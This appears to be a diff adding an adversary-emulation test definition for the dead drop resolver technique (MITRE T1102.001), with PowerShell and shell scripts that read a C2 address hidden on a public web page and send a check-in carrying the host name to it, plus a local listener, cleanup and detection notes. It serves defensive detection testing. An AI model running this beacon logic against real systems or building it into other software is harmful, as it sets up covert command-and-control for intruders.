@@ -1,0 +1,218 @@
+attack_technique: T1102.001
+display_name: 'Web Service: Dead Drop Resolver'
+tactics:
+  - command-and-control
+description: Adversaries publish their real C2 address on a legitimate web service (GitHub, Pastebin, social media,
+  Steam, Telegram) and have implants read it from there, so the implant only contacts trusted sites first and the
+  C2 can be changed without touching it.
+defenses:
+  - Proxy logging of scripting engines fetching raw content from paste and code-hosting sites.
+  - Alerting when such a fetch is followed by a connection to an address that appears in the content.
+tests:
+  - id: ab526ce9-7c32-5877-bcf9-26d639b90fe1
+    name: C2 address read from a dead drop on a public web service (Windows)
+    description: Fetches a page from a public web service (by default a README on GitHub) and looks for the C2 address
+      hidden in it as simtest-c2[host:port], the way malware reads its real C2 from a GitHub, Pastebin, Steam or
+      Telegram page. Put that marker in a gist or paste of your own and pass its URL to have the test beacon to
+      your lab C2; without it the test beacons to its own listener on 127.0.0.1.
+    source:
+      type: original
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internet
+    input_arguments:
+      dead_drop_url:
+        description: Public page holding simtest-c2[host:port] (a gist, paste or profile you control).
+        type: url
+        default: https://raw.githubusercontent.com/redcanaryco/atomic-red-team/a0e3f9bc69fed2fd711bd1f1aa87a40c33482fe6/README.md
+      port:
+        description: Port on 127.0.0.1 for the test's own listener (nothing else should use it).
+        type: integer
+        default: 18201
+    execute:
+      shell: powershell
+      command: |
+        $d = "$env:TEMP\simtest-T1102.001"
+        Remove-Item $d -Recurse -Force -ErrorAction SilentlyContinue
+        New-Item -ItemType Directory $d -Force | Out-Null
+        Set-Content "$d\listener.ps1" @'
+        param([int]$Port, [string]$Out)
+        New-Item -ItemType Directory $Out -Force | Out-Null
+        $map = @{}
+        $rf = Join-Path (Split-Path $Out) "responses.json"
+        if (Test-Path $rf) { (Get-Content $rf -Raw | ConvertFrom-Json).PSObject.Properties | ForEach-Object { $map[$_.Name] = [string]$_.Value } }
+        $l = New-Object Net.Sockets.TcpListener([Net.IPAddress]::Loopback, $Port)
+        $l.Start()
+        Set-Content (Join-Path $Out "ready") ""
+        $n = 0
+        while ($true) {
+          $c = $l.AcceptTcpClient()
+          try {
+            $s = $c.GetStream(); $s.ReadTimeout = 5000
+            $buf = New-Object byte[] 65536; $ms = New-Object IO.MemoryStream; $hdrEnd = -1
+            while ($hdrEnd -lt 0) {
+              $r = $s.Read($buf, 0, $buf.Length); if ($r -le 0) { break }; $ms.Write($buf, 0, $r)
+              $hdrEnd = [Text.Encoding]::ASCII.GetString($ms.ToArray()).IndexOf("`r`n`r`n")
+            }
+            if ($hdrEnd -lt 0) { $c.Close(); continue }
+            $head = [Text.Encoding]::ASCII.GetString($ms.ToArray(), 0, $hdrEnd)
+            $cl = 0; if ($head -match "(?im)^Content-Length:\s*(\d+)") { $cl = [int]$Matches[1] }
+            while ($ms.Length -lt $hdrEnd + 4 + $cl) { $r = $s.Read($buf, 0, $buf.Length); if ($r -le 0) { break }; $ms.Write($buf, 0, $r) }
+            $all = $ms.ToArray(); $n++
+            $lines = $head -split "`r`n"
+            $info = ($lines | Where-Object { $_ -match "^(Host|User-Agent):" }) -join " | "
+            Add-Content (Join-Path $Out "requests.log") "$($lines[0]) | $info | body $($all.Length - $hdrEnd - 4) bytes"
+            $bodyLen = $all.Length - $hdrEnd - 4
+            $body = New-Object byte[] $bodyLen
+            if ($bodyLen -gt 0) { [Array]::Copy($all, $hdrEnd + 4, $body, 0, $bodyLen) }
+            [IO.File]::WriteAllBytes((Join-Path $Out "body-$n.bin"), $body)
+            $path = ($lines[0] -split " ")[1] -replace "\?.*$", ""
+            $reply = if ($map.ContainsKey($path)) { $map[$path] } else { "ok" }
+            $rb = [Text.Encoding]::ASCII.GetBytes($reply)
+            $hb = [Text.Encoding]::ASCII.GetBytes("HTTP/1.1 200 OK`r`nContent-Type: text/plain`r`nContent-Length: $($rb.Length)`r`nConnection: close`r`n`r`n")
+            $s.Write($hb, 0, $hb.Length); $s.Write($rb, 0, $rb.Length)
+          } catch { } finally { $c.Close() }
+        }
+        '@
+        $lp = Start-Process powershell.exe -ArgumentList "-NoProfile -ExecutionPolicy Bypass -File `"$d\listener.ps1`" -Port #{port} -Out `"$d\rx`"" -PassThru -WindowStyle Hidden
+        Set-Content "$d\listener.pid" $lp.Id
+        foreach ($i in 1..40) { if (Test-Path "$d\rx\ready") { break }; Start-Sleep -Milliseconds 250 }
+        if (-not (Test-Path "$d\rx\ready")) { Write-Error "the test listener did not start"; exit 1 }
+
+        [Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12
+        try { $page = (Invoke-WebRequest -Uri "#{dead_drop_url}" -UseBasicParsing -TimeoutSec 20).Content } catch { Write-Error "could not fetch the dead drop: $_"; exit 1 }
+        Write-Output "fetched $($page.Length) characters from the dead drop"
+        $c2 = if ($page -match "simtest-c2\[([^\]]+)\]") { $Matches[1] } else { Write-Output "no simtest-c2[host:port] marker on the page; using the test's own listener"; "127.0.0.1:#{port}" }
+        Write-Output "C2 address taken from the dead drop: $c2"
+        try { Invoke-WebRequest -Uri "http://$c2/checkin?host=$env:COMPUTERNAME" -UseBasicParsing -TimeoutSec 10 | Out-Null } catch { Write-Error "check-in to $c2 failed: $_"; exit 1 }
+        Write-Output "checked in to $c2"
+        Stop-Process -Id (Get-Content "$d\listener.pid") -Force -ErrorAction SilentlyContinue
+        exit 0
+    success_criteria: The page is fetched and the check-in to the address found there (or the local listener) succeeds.
+    cleanup:
+      shell: powershell
+      command: |
+        $d = "$env:TEMP\simtest-T1102.001"
+        Get-ChildItem $d -Filter *.pid -ErrorAction SilentlyContinue | ForEach-Object { Stop-Process -Id (Get-Content $_.FullName) -Force -ErrorAction SilentlyContinue }
+        Start-Sleep -Seconds 1
+        Remove-Item $d -Recurse -Force -ErrorAction SilentlyContinue
+      verify: |
+        $d = "$env:TEMP\simtest-T1102.001"
+        if (Get-CimInstance Win32_Process -Filter "Name='powershell.exe'" | Where-Object { $_.CommandLine -like "*$d*" }) { exit 1 }
+        if (Test-Path $d) { exit 1 }
+        exit 0
+    analyst_notes:
+      triage: 'Scripts and unusual processes (PowerShell, python, curl, sh) making regular HTTP requests to one
+        host, fetching instructions and acting on them, especially with odd user agents, fixed intervals or encoded
+        parameters. On the network: beacon timing, small regular requests and data in URLs or bodies that doesn''t
+        fit the claimed application. Dead drops show as a script fetching from GitHub, Pastebin or similar and then
+        connecting to an address that appears in that content.'
+      false_positives: Update checkers, monitoring agents and developer tools poll services too. Scripting engines
+        doing it on a schedule, to hosts nobody else contacts, are the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1102/001/
+  - id: 973cd76e-9c77-5c97-b395-26a01a311c56
+    name: C2 address read from a dead drop on a public web service (Linux, macOS)
+    description: Fetches a page from a public web service (by default a README on GitHub) and looks for the C2 address
+      hidden in it as simtest-c2[host:port], the way malware reads its real C2 from a GitHub, Pastebin, Steam or
+      Telegram page. Put that marker in a gist or paste of your own and pass its URL to have the test beacon to
+      your lab C2; without it the test beacons to its own listener on 127.0.0.1.
+    source:
+      type: original
+    platforms:
+      - linux
+      - macos
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internet
+    input_arguments:
+      dead_drop_url:
+        description: Public page holding simtest-c2[host:port] (a gist, paste or profile you control).
+        type: url
+        default: https://raw.githubusercontent.com/redcanaryco/atomic-red-team/a0e3f9bc69fed2fd711bd1f1aa87a40c33482fe6/README.md
+      port:
+        description: Port on 127.0.0.1 for the test's own listener (nothing else should use it).
+        type: integer
+        default: 18201
+    dependencies:
+      - check: command -v python3 >/dev/null 2>&1 && command -v curl >/dev/null 2>&1
+        shell: sh
+        description: python3 (for the test's local listener) and curl are installed
+    execute:
+      shell: sh
+      command: |
+        d=/tmp/simtest-T1102.001
+        rm -rf "$d"; mkdir -p "$d" || exit 1
+        cat > "$d/listener.py" <<'PYEOF'
+        import http.server, json, os, sys
+        port, out = int(sys.argv[1]), sys.argv[2]
+        os.makedirs(out, exist_ok=True)
+        resp_file = os.path.join(os.path.dirname(out), "responses.json")
+        responses = json.load(open(resp_file)) if os.path.exists(resp_file) else {}
+        count = [0]
+        class H(http.server.BaseHTTPRequestHandler):
+            def _handle(self):
+                n = int(self.headers.get("Content-Length") or 0)
+                body = self.rfile.read(n) if n else b""
+                count[0] += 1
+                with open(os.path.join(out, "requests.log"), "a") as f:
+                    f.write("%s %s | Host: %s | User-Agent: %s | body %d bytes\n" % (
+                        self.command, self.path, self.headers.get("Host"), self.headers.get("User-Agent"), len(body)))
+                with open(os.path.join(out, "body-%d.bin" % count[0]), "wb") as f:
+                    f.write(body)
+                reply = str(responses.get(self.path.split("?")[0], "ok")).encode()
+                self.send_response(200)
+                self.send_header("Content-Type", "text/plain")
+                self.send_header("Content-Length", str(len(reply)))
+                self.end_headers()
+                self.wfile.write(reply)
+            do_GET = do_POST = do_PUT = _handle
+            def log_message(self, *args):
+                pass
+        server = http.server.HTTPServer(("127.0.0.1", port), H)
+        open(os.path.join(out, "ready"), "w").close()
+        server.serve_forever()
+        PYEOF
+        ( python3 "$d/listener.py" "#{port}" "$d/rx" > "$d/rx.log" 2>&1 < /dev/null & echo $! > "$d/listener.pid" )
+        i=0; while [ ! -f "$d/rx/ready" ] && [ $i -lt 40 ]; do sleep 0.25; i=$((i+1)); done
+        [ -f "$d/rx/ready" ] || { echo "the test listener did not start"; cat "$d/rx.log"; exit 1; }
+
+        page=$(curl -fsS --max-time 20 "#{dead_drop_url}") || { echo "could not fetch the dead drop"; exit 1; }
+        echo "fetched $(printf '%s' "$page" | wc -c | tr -d ' ') bytes from the dead drop"
+        c2=$(printf '%s' "$page" | sed -n 's/.*simtest-c2\[\([^]]*\)\].*/\1/p' | head -n 1)
+        if [ -z "$c2" ]; then echo "no simtest-c2[host:port] marker on the page; using the test's own listener"; c2=127.0.0.1:#{port}; fi
+        echo "C2 address taken from the dead drop: $c2"
+        curl -fsS --max-time 10 "http://$c2/checkin?host=$(hostname)" > /dev/null || { echo "check-in to $c2 failed"; exit 1; }
+        echo "checked in to $c2"
+        kill "$(cat "$d/listener.pid")" 2>/dev/null
+    success_criteria: The page is fetched and the check-in to the address found there (or the local listener) succeeds.
+    cleanup:
+      shell: sh
+      command: |
+        d=/tmp/simtest-T1102.001
+        for f in "$d"/*.pid; do [ -f "$f" ] && kill "$(cat "$f")" 2>/dev/null; done
+        sleep 1
+        rm -rf "$d"
+      verify: '[ ! -e /tmp/simtest-T1102.001 ]'
+    analyst_notes:
+      triage: 'Scripts and unusual processes (PowerShell, python, curl, sh) making regular HTTP requests to one
+        host, fetching instructions and acting on them, especially with odd user agents, fixed intervals or encoded
+        parameters. On the network: beacon timing, small regular requests and data in URLs or bodies that doesn''t
+        fit the claimed application. Dead drops show as a script fetching from GitHub, Pastebin or similar and then
+        connecting to an address that appears in that content.'
+      false_positives: Update checkers, monitoring agents and developer tools poll services too. Scripting engines
+        doing it on a schedule, to hosts nobody else contacts, are the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1102/001/
